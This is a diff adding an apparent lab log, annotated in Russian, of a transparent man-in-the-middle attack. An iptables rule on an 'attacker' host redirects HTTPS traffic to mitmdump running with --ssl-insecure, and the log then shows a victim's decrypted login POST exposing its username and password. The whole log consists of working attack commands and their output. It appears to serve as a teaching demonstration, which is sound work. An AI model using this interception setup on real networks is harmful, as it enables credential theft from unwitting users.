@@ -1,0 +1,29 @@
+=== Настройка перенаправления трафика на атакующем ===
+root@attacker:/# iptables -t nat -A PREROUTING -i eth0 -p tcp --dport 443 -j REDIRECT --to-port 8080
+
+=== Запуск mitmproxy (mitmdump) ===
+root@attacker:/# mitmdump --mode transparent --showhost --ssl-insecure --flow-detail 3
+[17:10:40.330] Transparent Proxy listening at *:8080.
+
+=== Перехваченный HTTPS-запрос от жертвы ===
+[17:10:58.094][10.0.0.3:52688] client connect
+[17:10:58.095][10.0.0.3:52688] server connect 10.0.0.2:443
+10.0.0.3:52688: POST https://10.0.0.2/index.php
+    Host: 10.0.0.2
+    User-Agent: curl/8.18.0
+    Accept: */*
+    Content-Length: 43
+    Content-Type: application/x-www-form-urlencoded
+
+    username: admin
+    password: supersecretpassword
+
+ << 200 OK 512b
+    Date: Wed, 11 Mar 2026 17:10:58 GMT
+    Server: Apache/2.4.56 (Debian)
+    X-Powered-By: PHP/8.0.30
+    Vary: Accept-Encoding
+    Content-Length: 512
+    Content-Type: text/html; charset=UTF-8
+
+(В теле расшифрованного HTTPS-запроса четко видны переданные учетные данные: username=admin и password=supersecretpassword)
